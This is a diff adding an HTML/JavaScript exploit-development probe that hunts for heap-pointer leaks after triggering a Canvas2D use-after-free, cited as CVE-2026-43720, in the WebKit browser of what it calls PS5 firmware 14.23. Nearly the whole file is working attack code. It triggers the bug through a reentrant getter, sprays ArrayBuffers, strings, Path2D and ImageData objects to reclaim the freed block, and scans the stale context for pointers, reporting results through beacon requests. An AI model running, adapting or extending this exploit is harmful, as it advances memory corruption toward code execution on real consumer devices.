@@ -1,0 +1,351 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width">
+<title>F11 cross-object reclaim leak hunt</title>
+</head>
+<body style="margin:0;background:#000">
+<pre id="log" style="position:fixed;inset:0;overflow:auto;margin:0;padding:8px;box-sizing:border-box;background:#000;color:#0f0;font:13px monospace;white-space:pre-wrap"></pre>
+<script>
+/* F11: cross-object / cross-size-class reclaim leak hunt for FW 14.23.
+
+   Why this exists: the f-series exhausted the SAME-TYPE reclaim leak
+   channels on CVE-2026-43720 (f4-E ArrayBuffer(768) double-free = NEGATIVE
+   "bmalloc zone mismatch", f5-A..E clean, f6-A..F clean 11/11, f7 BMR-side
+   = 4 SEGV channels zero leaks, f8-P0 pre-spray read = SEGV 13/13,
+   f9 state-stack = underflow-guarded). Every positive signal so far comes
+   from same-type Canvas2D reclaim REPAIRING the freed context block. The
+   untested class is what a DIFFERENT allocation lands on the freed block:
+
+     - f4-E tested exactly one foreign size (AB(768)) with ONE free path
+       (double-free via width=0/removeChild/GC pressure).
+     - Nobody swept foreign sizes around the actual context-block size or
+       tried other free paths (state churn + drop vs detach vs AB backing,
+       string/ArrayBufferView/Path2D/ImageData reclaim types).
+
+   Hypotheses, in priority order:
+     H1 cross-zone reclaim: a foreign object of the RIGHT size class lands
+        on the freed context block and its bytes are readable through the
+        stale wrapper as doubles (lineWidth / transform slots). If the
+        foreign object stores heap pointers at those offsets -> PTR! hits.
+     H2 free-list metadata: bmalloc per-size-class free lists store next
+        pointers inside the free block. Same-type spray repairs them before
+        any read (f8 verdict); a LATE read after a foreign reclaim may catch
+        a partially-repaired or never-repaired slot exposing a raw pointer.
+     H3 self-diagnose: if no candidate reclaims, emit NORECLAIM — that is
+        itself a data point extending the f4-E negative to more size classes.
+
+   Safety model (learned from f7/f8):
+     - Any pixel/drawImage/getImageData/toDataURL access on the confused
+       canvas BEFORE a successful reclaim SEGVs the WebProcess (f7 B/C/F,
+       f8 P0). This probe NEVER touches the pixel path. Reads go only
+       through getTransform()/lineWidth/globalAlpha on the stale wrapper,
+       which f8 showed fault only PRE-repair; post-repair they are safe.
+     - Each phase uses a FRESH trigger canvas and beacons around every
+       step, so a SEGV pinpoints the killer statement (repo discipline).
+     - Reads are wrapped in try/catch: a JS throw is an exception beacon,
+       absence of the next beacon after START-style entry = native crash.
+
+   Tunables: ?phase=A|B|C|D (default all), ?spray=N same-type repair
+   baseline per phase (default 40), ?hold=ms between phases (default 1200),
+   ?trials=N repeats per phase (default 2).
+   Beacon prefix: F11-. Verdict beacon: F11-VERDICT LEAK | CLEAN. */
+
+var Q = {};
+location.search.replace(/[?&]([^=&]+)=([^&]*)/g, function (_, k, v) { Q[k] = v; });
+var ONLY = (Q.phase || '').toUpperCase();
+var SPRAY = Math.max(8, Math.min(500, parseInt(Q.spray, 10) || 40));
+var HOLD = Math.max(0, Math.min(10000, parseInt(Q.hold, 10) || 1200));
+var TRIALS = Math.max(1, Math.min(5, parseInt(Q.trials, 10) || 2));
+
+var logEl = document.getElementById('log');
+function emit(tag, msg) {
+  var line = tag + ' ' + msg;
+  logEl.textContent += line + '\n';
+  try {
+    new Image().src = '/beacon/F11-' + encodeURIComponent(tag) +
+      '?d=' + encodeURIComponent(String(msg).slice(0, 350));
+  } catch (e) {}
+}
+
+var retained = [];
+
+/* ---- helpers ---------------------------------------------------------- */
+
+function hexpair(x) {
+  /* f64 bit pattern of a finite double, big-endian hex, like f6-F-HEX. */
+  var buf = new ArrayBuffer(8);
+  new Float64Array(buf)[0] = x;
+  var u = new Uint32Array(buf), s = '';
+  /* print hi then lo so logs read like memory order */
+  s += ('00000000' + u[1].toString(16)).slice(-8);
+  s += ('00000000' + u[0].toString(16)).slice(-8);
+  return s;
+}
+
+/* PS5 NKWebKit heap pointers observed in-repo live in the ~0x80xx_xxxx_xxxx
+   band (14.00/14.10 p-series logs). Keep it generous: any canonical-ish
+   48-bit userland value with a nonzero high dword is interesting. */
+function isPointerLike(x) {
+  if (!isFinite(x) || x <= 0) return false;
+  var buf = new ArrayBuffer(8);
+  new Float64Array(buf)[0] = x;
+  var u = new Uint32Array(buf);
+  var hi = u[1], lo = u[0];
+  if (hi < 0x40000000) return false;          /* exponent too small */
+  if (hi >= 0x43400000) return false;         /* huge float, likely real */
+  /* mantissa top bits give the address's upper bytes */
+  var expo = (hi >>> 20) & 0x7ff;             /* biased exponent 1023 => ~1 */
+  var frac = ((hi & 0xfffff) * 0x100000000 + lo);
+  /* reconstruct approximate integer magnitude */
+  var scale = expo - 1075;                    /* want ~2^47 => exp ~ 0x42f */
+  if (scale < 30 || scale > 50) return false;
+  var approx = frac * Math.pow(2, scale);
+  return approx >= 0x10000000 && approx <= 0x7fffffffffff;
+}
+
+function sentinel(r) {
+  return { a: 11.110011 + r, b: 22.220022 + r, c: 33.330033 + r,
+           d: 44.440044 + r, e: 55.550055 + r, f: 66.660066 + r };
+}
+function close(x, y) { return Math.abs(x - y) < 0.0001; }
+function matEq(m, v) {
+  return m && close(m.a, v.a) && close(m.b, v.b) && close(m.c, v.c) &&
+    close(m.d, v.d) && close(m.e, v.e) && close(m.f, v.f);
+}
+
+/* Trigger: desynchronized-getter reentrancy (f3 spelling, confirmed alive
+   11/11 on 14.23). Returns {canvas, inner, outer} or null. */
+function trigger(id) {
+  var canvas = document.createElement('canvas');
+  canvas.width = 1; canvas.height = 1;
+  document.body.appendChild(canvas);
+  retained.push(canvas);
+  var inner = null, getterFired = 0;
+  var opts = {};
+  Object.defineProperty(opts, 'desynchronized', {
+    get: function () {
+      getterFired++;
+      if (getterFired === 1) inner = canvas.getContext('2d');
+      return false;
+    },
+    enumerable: true
+  });
+  var outer = null;
+  try { outer = canvas.getContext('2d', opts); } catch (e) {
+    emit(id + '-TRIGERR', String(e));
+    return null;
+  }
+  retained.push(outer, inner);
+  var ok = !!(inner && outer !== inner);
+  emit(id + '-TRIGGER', 'getter=' + getterFired + '|inner=' + !!inner +
+    '|same=' + (outer === inner) + (ok ? '' : ' — PATCHED-shape'));
+  return ok ? { canvas: canvas, inner: inner, outer: outer } : null;
+}
+
+/* Same-type repair: spray contexts with sentinel; find the alias index.
+   Returns {sent, aliasIdx, sprayCtx} or null when not repaired. */
+function repairAndFindAlias(id, t, r) {
+  var sent = sentinel(r), sprayCtx = [];
+  for (var i = 0; i < SPRAY; i++) {
+    var c = document.createElement('canvas');
+    c.width = 1; c.height = 1;
+    var ctx = c.getContext('2d');
+    if (ctx) {
+      ctx.setTransform(sent.a, sent.b, sent.c, sent.d, sent.e, sent.f);
+      sprayCtx.push(ctx);
+      retained.push(c, ctx);
+    }
+  }
+  var m = null;
+  try { m = t.inner.getTransform(); } catch (e) {}
+  if (!m || !matEq(m, sent)) {
+    emit(id + '-NOREPAIR', 'stale wrapper does not read sentinel');
+    return null;
+  }
+  /* write distinctive values, scan for the alias */
+  var wv = { a: 99.001 + r, b: 88.002 + r, c: 77.003 + r,
+             d: 66.004 + r, e: 55.005 + r, f: 44.006 + r };
+  try { t.inner.setTransform(wv.a, wv.b, wv.c, wv.d, wv.e, wv.f); }
+  catch (e) { emit(id + '-W-ERR', String(e)); return null; }
+  var aliasIdx = -1;
+  for (var j = 0; j < sprayCtx.length; j++) {
+    try { if (matEq(sprayCtx[j].getTransform(), wv)) { aliasIdx = j; break; } }
+    catch (e) {}
+  }
+  emit(id + '-REPAIR', 'channel=Y alias=' + (aliasIdx >= 0 ? 'spray[' + aliasIdx + ']' : 'NONE'));
+  return { sent: sent, aliasIdx: aliasIdx, sprayCtx: sprayCtx };
+}
+
+/* Read stale-wrapper fields, beacon hex + pointer scan. */
+function scanStale(id, t) {
+  var hits = 0, parts = [];
+  var m = null;
+  try { m = t.inner.getTransform(); } catch (e) { emit(id + '-SCANERR', 'tx:' + e); }
+  if (m) {
+    ['a','b','c','d','e','f'].forEach(function (k) {
+      var hx = hexpair(m[k]);
+      parts.push(k + '=' + hx);
+      if (isPointerLike(m[k])) { hits++; emit(id + '-PTR!', 'tx.' + k + '=' + m[k] + ' hx=' + hx); }
+    });
+  }
+  try {
+    var lw = t.inner.lineWidth, ga = t.inner.globalAlpha, ml = t.inner.miterLimit;
+    parts.push('lw=' + hexpair(lw) + ' ga=' + hexpair(ga) + ' ml=' + hexpair(ml));
+    [['lineWidth', lw], ['globalAlpha', ga], ['miterLimit', ml]].forEach(function (p) {
+      if (isPointerLike(p[1])) { hits++; emit(id + '-PTR!', p[0] + '=' + p[1] + ' hx=' + hexpair(p[1])); }
+    });
+  } catch (e) { emit(id + '-SCANERR', 'props:' + e); }
+  emit(id + '-SCAN', parts.join(' ').slice(0, 340) + '|ptrhits=' + hits);
+  return hits;
+}
+
+/* ---- phases ----------------------------------------------------------- */
+
+/* A: foreign-size ArrayBuffer reclaim sweep. ABs are sprayed BEFORE the
+   same-type repair so they sit in the allocator's free lists when the
+   repair spray runs; scanStale then discriminates: sentinel read = block
+   repaired by same-type (foreign candidates lost); non-sentinel doubles
+   with no throw = foreign bytes visible through the stale wrapper =
+   potential leak window. */
+function phaseA(trial) {
+  var id = 'A' + trial;
+  var t = trigger(id);
+  if (!t) return Promise.resolve(false);
+  var SIZES = [256, 384, 512, 640, 768, 896, 1024, 1536, 2048];
+  var abs = [];
+  for (var s = 0; s < SIZES.length; s++) {
+    for (var i = 0; i < 200; i++) {
+      var ab = new ArrayBuffer(SIZES[s]);
+      /* fill with a recognizable non-pointer pattern */
+      new Float64Array(ab).fill(1.75);
+      abs.push(ab);
+    }
+  }
+  retained.push(abs);
+  emit(id + '-SPRAYED', 'AB sizes=' + SIZES.join(',') + ' x200');
+  return new Promise(function (resolve) {
+    setTimeout(function () {
+      var rep = repairAndFindAlias(id, t, trial);
+      var hits = scanStale(id, t);
+      emit(id + '-END', 'repaired=' + !!(rep && rep.aliasIdx >= 0) + '|ptrhits=' + hits);
+      resolve(hits > 0);
+    }, 300);
+  });
+}
+
+/* B: string reclaim. JSC strings carry pointer+length headers; if one
+   lands on the block, the transform slots read as length/tag combos. */
+function phaseB(trial) {
+  var id = 'B' + trial;
+  var t = trigger(id);
+  if (!t) return Promise.resolve(false);
+  var strs = [];
+  for (var i = 0; i < 2000; i++) {
+    strs.push(('S' + i + 'ABCDEFGH').repeat(12)); /* ~120 chars each */
+  }
+  retained.push(strs);
+  emit(id + '-SPRAYED', 'strings=2000 len~120');
+  return new Promise(function (resolve) {
+    setTimeout(function () {
+      var rep = repairAndFindAlias(id, t, trial);
+      var hits = scanStale(id, t);
+      emit(id + '-END', 'repaired=' + !!(rep && rep.aliasIdx >= 0) + '|ptrhits=' + hits);
+      resolve(hits > 0);
+    }, 300);
+  });
+}
+
+/* C: Path2D + ImageData reclaim (WebKit-side allocations, possibly a
+   different zone than bmalloc-JS — tests the zone-mismatch theory from a
+   second direction). */
+function phaseC(trial) {
+  var id = 'C' + trial;
+  var t = trigger(id);
+  if (!t) return Promise.resolve(false);
+  var objs = [];
+  for (var i = 0; i < 800; i++) {
+    try {
+      var p = new Path2D();
+      p.rect(i % 64, 0, 1, 1);
+      objs.push(p);
+      objs.push(new ImageData(8, 24)); /* 768-byte backing, WebKit alloc */
+    } catch (e) {}
+  }
+  retained.push(objs);
+  emit(id + '-SPRAYED', 'path2d+imagedata pairs=' + (objs.length / 2));
+  return new Promise(function (resolve) {
+    setTimeout(function () {
+      var rep = repairAndFindAlias(id, t, trial);
+      var hits = scanStale(id, t);
+      emit(id + '-END', 'repaired=' + !!(rep && rep.aliasIdx >= 0) + '|ptrhits=' + hits);
+      resolve(hits > 0);
+    }, 300);
+  });
+}
+
+/* D: late-read experiment. Same-type repair FIRST (safe reads proven),
+   then FREE the alias context (removeChild + drop refs + churn), let
+   foreign objects (AB mix) land, then READ AGAIN through the stale
+   wrapper. Post-repair the internal pointers were re-initialized (f8
+   conclusion), so a read here should survive even without reclaim —
+   and if foreign bytes show up as doubles, that is the leak window
+   f8 could not reach. */
+function phaseD(trial) {
+  var id = 'D' + trial;
+  var t = trigger(id);
+  if (!t) return Promise.resolve(false);
+  var rep = repairAndFindAlias(id, t, trial);
+  if (!rep) return Promise.resolve(false);
+  var alias = rep.sprayCtx[rep.aliasIdx];
+  /* free the alias carrier */
+  try {
+    if (alias.canvas) { alias.canvas.width = 0; document.body.removeChild(alias.canvas); }
+  } catch (e) { emit(id + '-FREEERR', String(e)); }
+  rep.sprayCtx[rep.aliasIdx] = null;
+  var abs = [];
+  for (var s = 0; s < 3; s++) {
+    var SZ = [512, 768, 1024][s];
+    for (var i = 0; i < 300; i++) { var ab = new ArrayBuffer(SZ); new Float64Array(ab).fill(2.5); abs.push(ab); }
+  }
+  retained.push(abs);
+  emit(id + '-REFREE', 'alias freed, AB 512/768/1024 x300 sprayed');
+  return new Promise(function (resolve) {
+    setTimeout(function () {
+      var hits = scanStale(id, t);
+      emit(id + '-END', 'lateRead ptrhits=' + hits);
+      resolve(hits > 0);
+    }, 300);
+  });
+}
+
+/* ---- driver ----------------------------------------------------------- */
+
+(async function () {
+  emit('START', 'ua=' + navigator.userAgent.slice(0, 90) +
+    '|spray=' + SPRAY + '|trials=' + TRIALS + '|phase=' + (ONLY || 'ALL'));
+  var phases = [];
+  if (!ONLY || ONLY === 'A') phases.push(['A', phaseA]);
+  if (!ONLY || ONLY === 'B') phases.push(['B', phaseB]);
+  if (!ONLY || ONLY === 'C') phases.push(['C', phaseC]);
+  if (!ONLY || ONLY === 'D') phases.push(['D', phaseD]);
+  var leaked = false;
+  for (var pi = 0; pi < phases.length; pi++) {
+    var name = phases[pi][0], fn = phases[pi][1];
+    for (var tr = 1; tr <= TRIALS; tr++) {
+      emit('P' + name + '-BEGIN', 'trial=' + tr + '/' + TRIALS);
+      try {
+        var hit = await fn(tr);
+        if (hit) leaked = true;
+      } catch (e) { emit('P' + name + '-ERR', String(e)); }
+      if (HOLD) await new Promise(function (res) { setTimeout(res, HOLD); });
+    }
+  }
+  emit('VERDICT', leaked ? 'LEAK' : 'CLEAN');
+  emit('ALIVE', 'probe completed');
+  window.__f11 = retained;
+})();
+</script>
+</body>
+</html>
